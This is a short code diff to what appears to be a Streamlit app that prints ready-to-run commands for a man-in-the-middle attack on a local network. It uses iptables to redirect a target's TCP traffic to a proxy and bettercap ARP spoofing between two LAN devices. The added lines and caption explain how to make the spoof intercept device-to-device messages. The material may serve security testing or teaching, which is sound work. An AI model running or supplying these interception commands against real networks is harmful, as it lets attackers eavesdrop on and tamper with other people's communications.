@@ -486,8 +486,13 @@ with tab1:
             f"sudo iptables -t nat -A PREROUTING -i {iface} -s {sip} "
             f"-p tcp --dport {dport} -j REDIRECT --to-port {PROXY_PORT}\n"
             f"sudo bettercap -iface {iface} -eval "
-            f"\"set arp.spoof.targets {sip},{rip}; set arp.spoof.fullduplex true; arp.spoof on\"",
+            f"\"set arp.spoof.internal true; set arp.spoof.targets {sip},{rip}; "
+            f"set arp.spoof.fullduplex true; arp.spoof on\"",
             language="bash")
+    st.caption("`arp.spoof.internal true` is essential here: it poisons traffic "
+               "**between the two LAN devices** (sender↔receiver), not toward the "
+               "internet gateway. Without it bettercap only spoofs the gateway and the "
+               "sender→receiver messages never reach you.")
     st.caption("Leave bettercap running — it holds the spoof. Ctrl+C restores the network. "
                "The proxy auto-detects each connection's real destination port, so it "
                "relays to the receiver on whatever port the sender actually used.")
